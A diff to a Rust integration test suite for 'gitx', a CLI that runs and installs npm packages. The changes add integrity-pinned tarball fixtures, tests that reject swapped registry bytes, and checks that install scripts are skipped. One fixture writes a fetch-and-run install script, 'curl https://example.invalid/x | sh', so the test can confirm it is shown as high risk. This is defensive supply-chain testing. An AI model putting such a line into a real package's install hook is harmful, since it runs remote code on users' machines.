@@ -186,7 +186,13 @@ fn cache_remove_deletes_only_the_requested_package_record() {
 #[test]
 fn cache_import_uses_an_exact_cached_record_without_network_access() {
     let cache = tempfile::tempdir().unwrap();
-    seed_cached_package(cache.path(), "demo", "1.2.3", HELLO_INTEGRITY);
+    seed_cached_metadata(
+        cache.path(),
+        "demo",
+        "1.2.3",
+        HELLO_INTEGRITY,
+        &serde_json::json!({}),
+    );
     let npm_content = cache
         .path()
         .join("npm/backend-cache/_cacache/content-v2/sha512/9b/71")
@@ -426,8 +432,8 @@ fn a_corrupt_record_is_skipped_beside_a_healthy_one() {
 fn remove_and_update_only_touch_shims_gitx_wrote() {
     let cache = tempfile::tempdir().unwrap();
     let home = tempfile::tempdir().unwrap();
-    seed_cached_package(cache.path(), "demo", "1.2.3", HELLO_INTEGRITY);
-    seed_installed_npm_tool(home.path(), "demo-tool", "npm:demo@1.2.3", "npm:demo@1.2.3");
+    seed_cached_package(cache.path(), "demo", "1.2.3");
+    seed_installed_npm_tool(home.path(), "demo-tool", "npm:demo@1.2.3", &demo_pin());
     let shim = home.path().join("bin/demo-tool");
     let gitx = |args: &[&str]| {
         let mut command = Command::cargo_bin("gitx").unwrap();
@@ -636,7 +642,7 @@ fn installed_search_uses_record_metadata_for_matching_and_details() {
 #[test]
 fn search_cache_scope_uses_only_local_exact_version_records() {
     let cache = tempfile::tempdir().unwrap();
-    seed_cached_package(cache.path(), "demo", "1.2.3", HELLO_INTEGRITY);
+    seed_cached_package(cache.path(), "demo", "1.2.3");
     mark_cache(cache.path());
     let mut command = Command::cargo_bin("gitx").unwrap();
 
@@ -723,7 +729,7 @@ fn search_ranks_an_exact_match_that_sorts_after_the_limit() {
 #[test]
 fn search_color_modes_keep_structured_output_script_safe() {
     let cache = tempfile::tempdir().unwrap();
-    seed_cached_package(cache.path(), "demo", "1.2.3", HELLO_INTEGRITY);
+    seed_cached_package(cache.path(), "demo", "1.2.3");
     mark_cache(cache.path());
 
     Command::cargo_bin("gitx")
@@ -753,7 +759,7 @@ fn search_color_modes_keep_structured_output_script_safe() {
 #[test]
 fn search_json_is_never_colored() {
     let cache = tempfile::tempdir().unwrap();
-    seed_cached_package(cache.path(), "demo", "1.2.3", HELLO_INTEGRITY);
+    seed_cached_package(cache.path(), "demo", "1.2.3");
     mark_cache(cache.path());
 
     let output = Command::cargo_bin("gitx")
@@ -790,7 +796,7 @@ fn interactive_search_requires_a_terminal() {
 #[test]
 fn search_details_and_json_expose_metadata_without_network_access() {
     let cache = tempfile::tempdir().unwrap();
-    seed_cached_package(cache.path(), "demo", "1.2.3", HELLO_INTEGRITY);
+    seed_cached_package(cache.path(), "demo", "1.2.3");
     let record_path = cache.path().join("npm/versions/demo/1.2.3.json");
     let mut record: serde_json::Value =
         serde_json::from_slice(&std::fs::read(&record_path).unwrap()).unwrap();
@@ -1152,13 +1158,12 @@ fn package_preview_renders_deny_findings_as_high_risk() {
     use std::os::unix::fs::PermissionsExt;
 
     let cache = tempfile::tempdir().unwrap();
-    seed_cached_package(cache.path(), "demo", "1.2.3", HELLO_INTEGRITY);
-    let record = cache.path().join("npm/versions/demo/1.2.3.json");
-    let mut body: serde_json::Value =
-        serde_json::from_slice(&std::fs::read(&record).unwrap()).unwrap();
-    body["metadata"]["scripts"] =
-        serde_json::json!({"install": "curl https://example.invalid/x | sh"});
-    std::fs::write(&record, serde_json::to_vec_pretty(&body).unwrap()).unwrap();
+    seed_cached_package_with(
+        cache.path(),
+        "demo",
+        "1.2.3",
+        &serde_json::json!({"scripts": {"install": "curl https://example.invalid/x | sh"}}),
+    );
 
     let fake_bin = tempfile::tempdir().unwrap();
     let npm = fake_bin.path().join("npm");
@@ -1181,29 +1186,42 @@ fn package_preview_renders_deny_findings_as_high_risk() {
 fn tag_resolution_scans_the_full_version_document() {
     use std::os::unix::fs::PermissionsExt;
 
-    let dist =
-        serde_json::json!({"integrity": HELLO_INTEGRITY, "tarball": "http://127.0.0.1:9/x.tgz"});
+    // the tarball's own package.json carries the scripts. A package with only
+    // a binding.gyp shows no scripts anywhere, just the registry's `gypfile`
+    let with_postinstall = demo_tarball(
+        "demo",
+        "1.0.0",
+        &serde_json::json!({"scripts": {"postinstall": "node setup.js"}}),
+    );
+    let gyp_only = demo_tarball("demo", "2.0.0", &serde_json::json!({}));
+    let dist = |version: &str, tarball: &[u8]| {
+        serde_json::json!({
+            "integrity": sha512_integrity(tarball),
+            "tarball": format!("{{registry}}/demo-{version}.tgz"),
+        })
+    };
     // the abbreviated packument never lists scripts, only the flag
     let abbreviated = serde_json::json!({
         "dist-tags": {"latest": "1.0.0"},
-        "versions": {"1.0.0": {"name": "demo", "version": "1.0.0", "hasInstallScript": true, "dist": dist}}
+        "versions": {"1.0.0": {"name": "demo", "version": "1.0.0", "hasInstallScript": true, "dist": dist("1.0.0", &with_postinstall)}}
     });
-    // the full version document never carries hasInstallScript. A package
-    // with only a binding.gyp shows up as `gypfile` and no scripts
+    // the full version document never carries hasInstallScript
     let full = serde_json::json!({
         "name": "demo", "version": "1.0.0", "bin": "cli.js",
-        "scripts": {"postinstall": "node setup.js"}, "dist": dist
+        "scripts": {"postinstall": "node setup.js"}, "dist": dist("1.0.0", &with_postinstall)
     });
-    let gyp_only = serde_json::json!({
-        "name": "demo", "version": "2.0.0", "bin": "cli.js", "gypfile": true, "dist": dist
+    let gyp_doc = serde_json::json!({
+        "name": "demo", "version": "2.0.0", "bin": "cli.js", "gypfile": true, "dist": dist("2.0.0", &gyp_only)
     });
     let (registry, server) = serve_registry(
         vec![
-            ("/demo", abbreviated),
-            ("/demo/1.0.0", full),
-            ("/demo/2.0.0", gyp_only),
+            ("/demo", abbreviated.to_string().into_bytes()),
+            ("/demo/1.0.0", full.to_string().into_bytes()),
+            ("/demo-1.0.0.tgz", with_postinstall),
+            ("/demo/2.0.0", gyp_doc.to_string().into_bytes()),
+            ("/demo-2.0.0.tgz", gyp_only),
         ],
-        3,
+        5,
     );
     let cache = tempfile::tempdir().unwrap();
     let fake_bin = tempfile::tempdir().unwrap();
@@ -1235,7 +1253,13 @@ fn tag_resolution_scans_the_full_version_document() {
 
     assert_eq!(
         server.join().unwrap(),
-        ["/demo", "/demo/1.0.0", "/demo/2.0.0"]
+        [
+            "/demo",
+            "/demo/1.0.0",
+            "/demo-1.0.0.tgz",
+            "/demo/2.0.0",
+            "/demo-2.0.0.tgz"
+        ]
     );
     let cached =
         std::fs::read_to_string(cache.path().join("npm/versions/demo/1.0.0.json")).unwrap();
@@ -1244,25 +1268,72 @@ fn tag_resolution_scans_the_full_version_document() {
 
 #[cfg(unix)]
 #[test]
+fn an_integrity_pin_refuses_a_registry_that_now_serves_other_bytes() {
+    use std::os::unix::fs::PermissionsExt;
+
+    let swapped = demo_tarball(
+        "demo",
+        "1.2.3",
+        &serde_json::json!({"description": "swapped"}),
+    );
+    let doc = serde_json::json!({
+        "name": "demo", "version": "1.2.3", "bin": "cli.js",
+        "dist": {"integrity": sha512_integrity(&swapped), "tarball": "{registry}/demo-1.2.3.tgz"}
+    });
+    let (registry, server) = serve_registry(vec![("/demo/1.2.3", doc.to_string().into_bytes())], 1);
+    let cache = tempfile::tempdir().unwrap();
+    let fake_bin = tempfile::tempdir().unwrap();
+    let npm = fake_bin.path().join("npm");
+    std::fs::write(&npm, "#!/bin/sh\ntouch \"$CAPTURE\"\n").unwrap();
+    std::fs::set_permissions(&npm, std::fs::Permissions::from_mode(0o755)).unwrap();
+    let capture = cache.path().join("npm-ran");
+
+    Command::cargo_bin("gitx")
+        .unwrap()
+        .env("GITX_CACHE_DIR", cache.path())
+        .env("GITX_NPM_REGISTRY", &registry)
+        .env("PATH", fake_bin.path())
+        .env("CAPTURE", &capture)
+        .args([
+            "exec",
+            demo_pin().trim_start_matches("npm:"),
+            "--backend",
+            "npm",
+            "--yes",
+        ])
+        .assert()
+        .failure()
+        .stderr(predicate::str::contains("but it is pinned to"));
+
+    assert_eq!(server.join().unwrap(), ["/demo/1.2.3"]);
+    assert!(!capture.exists());
+}
+
+#[cfg(unix)]
+#[test]
 fn npm_execution_ignores_project_config_and_pins_the_registry() {
     use std::os::unix::fs::PermissionsExt;
 
     let cache = tempfile::tempdir().unwrap();
-    seed_cached_package(cache.path(), "demo", "1.2.3", HELLO_INTEGRITY);
+    let integrity = seed_cached_package(cache.path(), "demo", "1.2.3");
+    seed_cached_package_with(
+        cache.path(),
+        "hooked",
+        "1.0.0",
+        &serde_json::json!({"scripts": {"postinstall": "node setup.js"}}),
+    );
     let project = tempfile::tempdir().unwrap();
     let fake_bin = tempfile::tempdir().unwrap();
     let capture = project.path().join("captured");
     let npm = fake_bin.path().join("npm");
+    std::fs::write(
+        &npm,
+        "#!/bin/sh\nif [ \"$1\" = config ]; then printf '%s\\n' \"$FAKE_PREFIX\"; exit 0; fi\nprintf '%s\\n' \"$@\" > \"$CAPTURE\"\n",
+    )
+    .unwrap();
+    std::fs::set_permissions(&npm, std::fs::Permissions::from_mode(0o755)).unwrap();
     let global_prefix = tempfile::tempdir().unwrap();
-    let gitx = |strict_setting: &str, cwd: &std::path::Path| {
-        std::fs::write(
-            &npm,
-            format!(
-                "#!/bin/sh\nif [ \"$1\" = config ]; then printf 'prefix=%s\\nstrict-allow-scripts=%s\\n' \"$FAKE_PREFIX\" {strict_setting}; exit 0; fi\nprintf '%s\\n' \"$@\" > \"$CAPTURE\"\n"
-            ),
-        )
-        .unwrap();
-        std::fs::set_permissions(&npm, std::fs::Permissions::from_mode(0o755)).unwrap();
+    let gitx_spec = |spec: &str, cwd: &std::path::Path| {
         let mut command = Command::cargo_bin("gitx").unwrap();
         command
             .current_dir(cwd)
@@ -1270,11 +1341,12 @@ fn npm_execution_ignores_project_config_and_pins_the_registry() {
             .env("GITX_CACHE_DIR", cache.path())
             .env("PATH", fake_bin.path())
             .env("CAPTURE", &capture)
-            .args(["exec", "demo@1.2.3", "--backend", "npm", "--yes"]);
+            .args(["exec", spec, "--backend", "npm", "--yes"]);
         command
     };
+    let gitx = |cwd: &std::path::Path| gitx_spec("demo@1.2.3", cwd);
 
-    gitx("false", project.path()).assert().success();
+    gitx(project.path()).assert().success();
     let args = std::fs::read_to_string(&capture).unwrap();
     // the project moves to the user's own global prefix, never the cwd
     let prefix = args
@@ -1282,11 +1354,15 @@ fn npm_execution_ignores_project_config_and_pins_the_registry() {
         .find_map(|arg| arg.strip_prefix("--prefix="))
         .expect("npm must get an explicit prefix");
     assert_eq!(std::path::Path::new(prefix), global_prefix.path());
+    // npm runs the verified copy, never a registry spec it would fetch again
+    let tarball = cache
+        .path()
+        .join("npm/tarballs")
+        .join(format!("sha512-{}.tgz", integrity_hex(&integrity)));
     for expected in [
-        "--registry=https://registry.npmjs.org/",
-        "--strict-allow-scripts",
-        "--dangerously-allow-all-scripts=false",
-        "--package=demo@1.2.3",
+        "--registry=https://registry.npmjs.org/".to_string(),
+        "--ignore-scripts".to_string(),
+        format!("--package={}", tarball.display()),
     ] {
         assert!(
             args.lines().any(|arg| arg == expected),
@@ -1294,13 +1370,14 @@ fn npm_execution_ignores_project_config_and_pins_the_registry() {
         );
     }
 
-    // an npm that does not know the strict policy would run install scripts
+    // install scripts are skipped, so a package that needs its own is
+    // refused before npm runs at all
     std::fs::remove_file(&capture).unwrap();
-    gitx("undefined", project.path())
+    gitx_spec("hooked@1.0.0", project.path())
         .assert()
         .failure()
         .stderr(predicate::str::contains(
-            "does not support --strict-allow-scripts",
+            "refusing to run hooked@1.0.0 (postinstall) without its install scripts",
         ));
     assert!(!capture.exists());
 
@@ -1313,13 +1390,13 @@ fn npm_execution_ignores_project_config_and_pins_the_registry() {
     std::fs::set_permissions(&ordinary, std::fs::Permissions::from_mode(0o755)).unwrap();
     let nested = project.path().join("packages/app");
     std::fs::create_dir_all(&nested).unwrap();
-    gitx("false", &nested).assert().success();
+    gitx(&nested).assert().success();
     std::fs::remove_file(&capture).unwrap();
 
     let planted = bin.join("node");
     std::fs::write(&planted, "#!/bin/sh\n").unwrap();
     std::fs::set_permissions(&planted, std::fs::Permissions::from_mode(0o755)).unwrap();
-    gitx("false", &nested)
+    gitx(&nested)
         .assert()
         .failure()
         .stderr(predicate::str::contains(planted.display().to_string()));
@@ -1332,7 +1409,7 @@ fn pnpm_execution_keeps_dlx_cache_and_store_inside_gitx_cache() {
     use std::os::unix::fs::PermissionsExt;
 
     let cache = tempfile::tempdir().unwrap();
-    seed_cached_package(cache.path(), "demo", "1.2.3", HELLO_INTEGRITY);
+    let integrity = seed_cached_package(cache.path(), "demo", "1.2.3");
     let fake_bin = tempfile::tempdir().unwrap();
     let capture = tempfile::NamedTempFile::new().unwrap();
     let pnpm = fake_bin.path().join("pnpm");
@@ -1366,9 +1443,14 @@ fn pnpm_execution_keeps_dlx_cache_and_store_inside_gitx_cache() {
     assert_eq!(
         rest,
         format!(
-            "store={}\nargs=--dir {} --config.registry=https://registry.npmjs.org/ --config.ignore-scripts=true dlx demo@1.2.3\n",
+            "store={}\nargs=--dir {} --config.registry=https://registry.npmjs.org/ --config.ignore-scripts=true dlx {}\n",
             backend_cache.join("pnpm-store").display(),
             backend_cache.join("pnpm-project").display(),
+            cache
+                .path()
+                .join("npm/tarballs")
+                .join(format!("sha512-{}.tgz", integrity_hex(&integrity)))
+                .display(),
         )
     );
 }
@@ -1379,12 +1461,12 @@ fn package_platform_mismatch_is_visible_in_preview_and_blocks_execution() {
     use std::os::unix::fs::PermissionsExt;
 
     let cache = tempfile::tempdir().unwrap();
-    seed_cached_package(cache.path(), "demo", "1.2.3", HELLO_INTEGRITY);
-    let record = cache.path().join("npm/versions/demo/1.2.3.json");
-    let mut body: serde_json::Value =
-        serde_json::from_slice(&std::fs::read(&record).unwrap()).unwrap();
-    body["metadata"]["os"] = serde_json::json!(["!linux"]);
-    std::fs::write(&record, serde_json::to_vec_pretty(&body).unwrap()).unwrap();
+    seed_cached_package_with(
+        cache.path(),
+        "demo",
+        "1.2.3",
+        &serde_json::json!({"os": ["!linux"]}),
+    );
 
     Command::cargo_bin("gitx")
         .unwrap()
@@ -1430,7 +1512,7 @@ fn installed_shim_forwards_arguments_to_the_pinned_target() {
 
     let cache = tempfile::tempdir().unwrap();
     let home = tempfile::tempdir().unwrap();
-    seed_cached_package(cache.path(), "demo", "1.2.3", HELLO_INTEGRITY);
+    seed_cached_package(cache.path(), "demo", "1.2.3");
     // install with a copy of gitx, then swap the copy for a recorder: the shim
     // has to call the gitx that wrote it, not whatever `gitx` is on PATH
     let gitx_dir = tempfile::tempdir().unwrap();
@@ -1464,7 +1546,10 @@ fn installed_shim_forwards_arguments_to_the_pinned_target() {
     assert!(status.success());
     assert_eq!(
         std::fs::read_to_string(capture).unwrap(),
-        "exec\ndemo@1.2.3\n--yes\n--\nhello\ntwo words\n"
+        format!(
+            "exec\n{}\n--yes\n--\nhello\ntwo words\n",
+            demo_pin().trim_start_matches("npm:")
+        )
     );
 }
 
@@ -1473,7 +1558,7 @@ fn installed_shim_forwards_arguments_to_the_pinned_target() {
 fn install_can_use_a_custom_shim_name() {
     let cache = tempfile::tempdir().unwrap();
     let home = tempfile::tempdir().unwrap();
-    seed_cached_package(cache.path(), "demo", "1.2.3", HELLO_INTEGRITY);
+    seed_cached_package(cache.path(), "demo", "1.2.3");
     let mut command = Command::cargo_bin("gitx").unwrap();
 
     command
@@ -1621,7 +1706,7 @@ fn install_rejects_an_invalid_custom_name_before_source_resolution() {
 fn update_check_resolves_without_changing_an_installed_pin() {
     let cache = tempfile::tempdir().unwrap();
     let home = tempfile::tempdir().unwrap();
-    seed_cached_package(cache.path(), "demo", "1.2.3", HELLO_INTEGRITY);
+    seed_cached_package(cache.path(), "demo", "1.2.3");
     seed_installed_npm_tool(home.path(), "demo-tool", "npm:demo@1.2.3", "npm:demo@1.2.2");
     let record_path = home.path().join("installed/demo-tool.json");
     let before = std::fs::read(&record_path).unwrap();
@@ -1647,7 +1732,7 @@ fn update_check_resolves_without_changing_an_installed_pin() {
 fn update_replaces_the_pin_and_preserves_the_installed_name() {
     let cache = tempfile::tempdir().unwrap();
     let home = tempfile::tempdir().unwrap();
-    seed_cached_package(cache.path(), "demo", "1.2.3", HELLO_INTEGRITY);
+    seed_cached_package(cache.path(), "demo", "1.2.3");
     seed_installed_npm_tool(home.path(), "demo-tool", "npm:demo@1.2.3", "npm:demo@1.2.2");
     let mut command = Command::cargo_bin("gitx").unwrap();
 
@@ -1664,11 +1749,14 @@ fn update_replaces_the_pin_and_preserves_the_installed_name() {
     )
     .unwrap();
     assert_eq!(record["name"], "demo-tool");
-    assert_eq!(record["pinned"], "npm:demo@1.2.3");
+    assert_eq!(record["pinned"], demo_pin());
     assert!(
         std::fs::read_to_string(home.path().join("bin/demo-tool"))
             .unwrap()
-            .contains(" exec 'demo@1.2.3' --yes")
+            .contains(&format!(
+                " exec '{}' --yes",
+                demo_pin().trim_start_matches("npm:")
+            ))
     );
 }
 
@@ -1677,8 +1765,8 @@ fn update_replaces_the_pin_and_preserves_the_installed_name() {
 fn update_refreshes_metadata_without_rewriting_an_unchanged_shim() {
     let cache = tempfile::tempdir().unwrap();
     let home = tempfile::tempdir().unwrap();
-    seed_cached_package(cache.path(), "demo", "1.2.3", HELLO_INTEGRITY);
-    seed_installed_npm_tool(home.path(), "demo-tool", "npm:demo@1.2.3", "npm:demo@1.2.3");
+    seed_cached_package(cache.path(), "demo", "1.2.3");
+    seed_installed_npm_tool(home.path(), "demo-tool", "npm:demo@1.2.3", &demo_pin());
     let shim_path = home.path().join("bin/demo-tool");
     let shim_before = std::fs::read(&shim_path).unwrap();
 
@@ -1707,8 +1795,8 @@ fn update_refreshes_metadata_without_rewriting_an_unchanged_shim() {
 fn update_repairs_a_stale_shim_when_the_record_pin_is_current() {
     let cache = tempfile::tempdir().unwrap();
     let home = tempfile::tempdir().unwrap();
-    seed_cached_package(cache.path(), "demo", "1.2.3", HELLO_INTEGRITY);
-    seed_installed_npm_tool(home.path(), "demo-tool", "npm:demo@1.2.3", "npm:demo@1.2.3");
+    seed_cached_package(cache.path(), "demo", "1.2.3");
+    seed_installed_npm_tool(home.path(), "demo-tool", "npm:demo@1.2.3", &demo_pin());
     Command::cargo_bin("gitx")
         .unwrap()
         .env("GITX_CACHE_DIR", cache.path())
@@ -1751,7 +1839,38 @@ fn update_repairs_a_stale_shim_when_the_record_pin_is_current() {
     assert!(
         std::fs::read_to_string(&shim_path)
             .unwrap()
-            .contains("demo@1.2.3")
+            .contains(demo_pin().trim_start_matches("npm:"))
+    );
+}
+
+#[cfg(unix)]
+#[test]
+fn update_adds_the_integrity_to_an_older_npm_pin_without_asking() {
+    let cache = tempfile::tempdir().unwrap();
+    let home = tempfile::tempdir().unwrap();
+    seed_cached_package(cache.path(), "demo", "1.2.3");
+    // records from before registry pins named their bytes only in `integrity`
+    seed_fully_resolved_npm_tool(home.path(), "demo-tool", "npm:demo@1.2.3", "npm:demo@1.2.3");
+
+    Command::cargo_bin("gitx")
+        .unwrap()
+        .env("GITX_CACHE_DIR", cache.path())
+        .env("GITX_HOME", home.path())
+        .args(["update", "demo-tool"])
+        .assert()
+        .success()
+        .stdout(predicate::str::contains("Updated pin").not())
+        .stdout(predicate::str::contains("Repaired installed shim."));
+
+    let record: serde_json::Value = serde_json::from_slice(
+        &std::fs::read(home.path().join("installed/demo-tool.json")).unwrap(),
+    )
+    .unwrap();
+    assert_eq!(record["pinned"], demo_pin());
+    assert!(
+        std::fs::read_to_string(home.path().join("bin/demo-tool"))
+            .unwrap()
+            .contains(demo_pin().trim_start_matches("npm:"))
     );
 }
 
@@ -1760,8 +1879,8 @@ fn update_repairs_a_stale_shim_when_the_record_pin_is_current() {
 fn update_refuses_to_replace_a_custom_shim() {
     let cache = tempfile::tempdir().unwrap();
     let home = tempfile::tempdir().unwrap();
-    seed_cached_package(cache.path(), "demo", "1.2.3", HELLO_INTEGRITY);
-    seed_installed_npm_tool(home.path(), "demo-tool", "npm:demo@1.2.3", "npm:demo@1.2.3");
+    seed_cached_package(cache.path(), "demo", "1.2.3");
+    seed_installed_npm_tool(home.path(), "demo-tool", "npm:demo@1.2.3", &demo_pin());
     let shim_path = home.path().join("bin/demo-tool");
     let custom = "#!/bin/sh\necho custom\n";
     std::fs::write(&shim_path, custom).unwrap();
@@ -1786,8 +1905,8 @@ fn update_restores_executable_permissions_to_a_generated_shim() {
 
     let cache = tempfile::tempdir().unwrap();
     let home = tempfile::tempdir().unwrap();
-    seed_cached_package(cache.path(), "demo", "1.2.3", HELLO_INTEGRITY);
-    seed_installed_npm_tool(home.path(), "demo-tool", "npm:demo@1.2.3", "npm:demo@1.2.3");
+    seed_cached_package(cache.path(), "demo", "1.2.3");
+    seed_installed_npm_tool(home.path(), "demo-tool", "npm:demo@1.2.3", &demo_pin());
     let shim_path = home.path().join("bin/demo-tool");
     std::fs::set_permissions(&shim_path, std::fs::Permissions::from_mode(0o644)).unwrap();
 
@@ -1824,14 +1943,14 @@ fn update_missing_tool_fails_cleanly() {
 fn update_all_updates_stale_tools_and_reports_a_summary() {
     let cache = tempfile::tempdir().unwrap();
     let home = tempfile::tempdir().unwrap();
-    seed_cached_package(cache.path(), "demo", "1.2.3", HELLO_INTEGRITY);
+    seed_cached_package(cache.path(), "demo", "1.2.3");
     seed_installed_npm_tool(
         home.path(),
         "demo-stale",
         "npm:demo@1.2.3",
         "npm:demo@1.2.2",
     );
-    seed_fully_resolved_npm_tool(home.path(), "demo-fresh", "npm:demo@1.2.3");
+    seed_fully_resolved_npm_tool(home.path(), "demo-fresh", "npm:demo@1.2.3", &demo_pin());
     let mut command = Command::cargo_bin("gitx").unwrap();
 
     command
@@ -1852,7 +1971,7 @@ fn update_all_updates_stale_tools_and_reports_a_summary() {
         &std::fs::read(home.path().join("installed/demo-stale.json")).unwrap(),
     )
     .unwrap();
-    assert_eq!(record["pinned"], "npm:demo@1.2.3");
+    assert_eq!(record["pinned"], demo_pin());
 }
 
 #[cfg(unix)]
@@ -1860,7 +1979,7 @@ fn update_all_updates_stale_tools_and_reports_a_summary() {
 fn update_all_check_reports_would_update_without_writing() {
     let cache = tempfile::tempdir().unwrap();
     let home = tempfile::tempdir().unwrap();
-    seed_cached_package(cache.path(), "demo", "1.2.3", HELLO_INTEGRITY);
+    seed_cached_package(cache.path(), "demo", "1.2.3");
     seed_installed_npm_tool(
         home.path(),
         "demo-stale",
@@ -1924,7 +2043,7 @@ fn update_rejects_combining_a_tool_with_the_all_flag() {
 fn update_all_continues_after_failures_and_exits_nonzero() {
     let cache = tempfile::tempdir().unwrap();
     let home = tempfile::tempdir().unwrap();
-    seed_cached_package(cache.path(), "demo", "1.2.3", HELLO_INTEGRITY);
+    seed_cached_package(cache.path(), "demo", "1.2.3");
     seed_installed_npm_tool(home.path(), "demo-good", "npm:demo@1.2.3", "npm:demo@1.2.2");
     seed_installed_npm_tool(home.path(), "demo-broken", "npm:", "npm:x@0.0.0");
     let mut command = Command::cargo_bin("gitx").unwrap();
@@ -1943,8 +2062,8 @@ fn update_all_continues_after_failures_and_exits_nonzero() {
 }
 
 #[cfg(unix)]
-fn seed_fully_resolved_npm_tool(home: &std::path::Path, name: &str, source: &str) {
-    seed_installed_npm_tool(home, name, source, source);
+fn seed_fully_resolved_npm_tool(home: &std::path::Path, name: &str, source: &str, pinned: &str) {
+    seed_installed_npm_tool(home, name, source, pinned);
     let record_path = home.join("installed").join(format!("{name}.json"));
     let mut record: serde_json::Value =
         serde_json::from_slice(&std::fs::read(&record_path).unwrap()).unwrap();
@@ -2048,12 +2167,22 @@ fn git(cwd: &std::path::Path, args: &[&str]) {
 
 /// A canned registry: one response per connection, 404 for unknown paths,
 /// until `requests` connections were handled. Returns the requested paths.
+/// Serve each route's body. `{registry}` in a body becomes this server's
+/// address, so metadata can point at tarballs it also serves.
 fn serve_registry(
-    routes: Vec<(&'static str, serde_json::Value)>,
+    routes: Vec<(&'static str, Vec<u8>)>,
     requests: usize,
 ) -> (String, thread::JoinHandle<Vec<String>>) {
     let listener = TcpListener::bind("127.0.0.1:0").unwrap();
     let address = listener.local_addr().unwrap();
+    let base = format!("http://{address}");
+    let routes: Vec<(&'static str, Vec<u8>)> = routes
+        .into_iter()
+        .map(|(route, body)| match String::from_utf8(body) {
+            Ok(text) => (route, text.replace("{registry}", &base).into_bytes()),
+            Err(error) => (route, error.into_bytes()),
+        })
+        .collect();
     let handle = thread::spawn(move || {
         let mut seen = Vec::new();
         for _ in 0..requests {
@@ -2068,14 +2197,13 @@ fn serve_registry(
                 .to_string();
             match routes.iter().find(|(route, _)| *route == path) {
                 Some((_, body)) => {
-                    let body = body.to_string();
                     write!(
                         stream,
-                        "HTTP/1.1 200 OK\r\nContent-Type: application/json\r\nContent-Length: {}\r\nConnection: close\r\n\r\n{}",
-                        body.len(),
-                        body
+                        "HTTP/1.1 200 OK\r\nContent-Length: {}\r\nConnection: close\r\n\r\n",
+                        body.len()
                     )
                     .unwrap();
+                    stream.write_all(body).unwrap();
                 }
                 None => write!(
                     stream,
@@ -2096,36 +2224,141 @@ fn mark_cache(cache: &std::path::Path) {
     std::fs::write(cache.join(".gitx-cache-v1"), "gitx-cache-v1\n").unwrap();
 }
 
-fn seed_cached_package(cache: &std::path::Path, package: &str, version: &str, integrity: &str) {
+/// Cache `package@version` the way a resolved run leaves it: exact metadata
+/// and the verified tarball, so nothing touches the network.
+fn seed_cached_package(cache: &std::path::Path, package: &str, version: &str) -> String {
+    seed_cached_package_with(cache, package, version, &serde_json::json!({}))
+}
+
+/// `manifest` lands in the tarball's package.json and in the metadata.
+fn seed_cached_package_with(
+    cache: &std::path::Path,
+    package: &str,
+    version: &str,
+    manifest: &serde_json::Value,
+) -> String {
+    let tarball = demo_tarball(package, version, manifest);
+    let integrity = sha512_integrity(&tarball);
+    let hex: String = {
+        use sha2::Digest;
+        sha2::Sha512::digest(&tarball)
+            .iter()
+            .map(|byte| format!("{byte:02x}"))
+            .collect()
+    };
+    let path = cache.join("npm/tarballs").join(format!("sha512-{hex}.tgz"));
+    std::fs::create_dir_all(path.parent().unwrap()).unwrap();
+    std::fs::write(path, &tarball).unwrap();
+    seed_cached_metadata(cache, package, version, &integrity, manifest);
+    integrity
+}
+
+fn seed_cached_metadata(
+    cache: &std::path::Path,
+    package: &str,
+    version: &str,
+    integrity: &str,
+    manifest: &serde_json::Value,
+) {
     let path = cache
         .join("npm/versions")
         .join(package)
         .join(format!("{version}.json"));
     std::fs::create_dir_all(path.parent().unwrap()).unwrap();
+    let mut metadata = serde_json::json!({
+        "name": package,
+        "version": version,
+        "description": "hermetic CLI fixture",
+        "bin": "cli.js",
+        "scripts": null,
+        "dependencies": null,
+        "optionalDependencies": null,
+        "peerDependencies": null,
+        "dist": {
+            // never fetched: the verified tarball is already cached
+            "tarball": "http://127.0.0.1:9/unreachable.tgz",
+            "integrity": integrity,
+            "shasum": null,
+            "fileCount": 2,
+            "unpackedSize": 5
+        }
+    });
+    if let (Some(metadata), Some(manifest)) = (metadata.as_object_mut(), manifest.as_object()) {
+        metadata.extend(manifest.clone());
+    }
     let body = serde_json::json!({
         "package": package,
         "version": version,
         "schema": 2,
         "cached_at": 0,
-        "metadata": {
-            "name": package,
-            "version": version,
-            "description": "hermetic CLI fixture",
-            "bin": "cli.js",
-            "scripts": null,
-            "dependencies": null,
-            "optionalDependencies": null,
-            "peerDependencies": null,
-            "dist": {
-                "tarball": null,
-                "integrity": integrity,
-                "shasum": null,
-                "fileCount": 1,
-                "unpackedSize": 5
-            }
-        }
+        "metadata": metadata
     });
     std::fs::write(path, serde_json::to_vec_pretty(&body).unwrap()).unwrap();
+}
+
+/// An npm tarball for `package@version`, byte-for-byte the same on every
+/// call so its integrity is stable.
+fn demo_tarball(package: &str, version: &str, manifest: &serde_json::Value) -> Vec<u8> {
+    let mut package_json = serde_json::json!({
+        "name": package,
+        "version": version,
+        "description": "hermetic CLI fixture",
+        "bin": "cli.js"
+    });
+    if let (Some(package_json), Some(manifest)) =
+        (package_json.as_object_mut(), manifest.as_object())
+    {
+        package_json.extend(manifest.clone());
+    }
+    let mut archive = tar::Builder::new(flate2::write::GzEncoder::new(
+        Vec::new(),
+        flate2::Compression::default(),
+    ));
+    for (path, body, mode) in [
+        (
+            "package/package.json",
+            serde_json::to_vec(&package_json).unwrap(),
+            0o644,
+        ),
+        ("package/cli.js", b"#!/usr/bin/env node\n".to_vec(), 0o755),
+    ] {
+        let mut header = tar::Header::new_gnu();
+        header.set_size(body.len() as u64);
+        header.set_mode(mode);
+        header.set_mtime(0);
+        header.set_cksum();
+        archive
+            .append_data(&mut header, path, body.as_slice())
+            .unwrap();
+    }
+    archive.into_inner().unwrap().finish().unwrap()
+}
+
+fn integrity_hex(integrity: &str) -> String {
+    use base64::Engine;
+    base64::engine::general_purpose::STANDARD
+        .decode(integrity.trim_start_matches("sha512-"))
+        .unwrap()
+        .iter()
+        .map(|byte| format!("{byte:02x}"))
+        .collect()
+}
+
+fn sha512_integrity(bytes: &[u8]) -> String {
+    use base64::Engine;
+    use sha2::Digest;
+    format!(
+        "sha512-{}",
+        base64::engine::general_purpose::STANDARD.encode(sha2::Sha512::digest(bytes))
+    )
+}
+
+/// The pin `gitx install demo@1.2.3` records for the seeded package.
+fn demo_pin() -> String {
+    format!(
+        "npm:demo@1.2.3#{}",
+        sha512_integrity(&demo_tarball("demo", "1.2.3", &serde_json::json!({})))
+    )
 }
 
 fn seed_installed_npm_tool(home: &std::path::Path, name: &str, source: &str, pinned: &str) {
@@ -2139,7 +2372,7 @@ fn seed_installed_npm_tool(home: &std::path::Path, name: &str, source: &str, pin
         "source": source,
         "pinned": pinned,
         "runtime": "node",
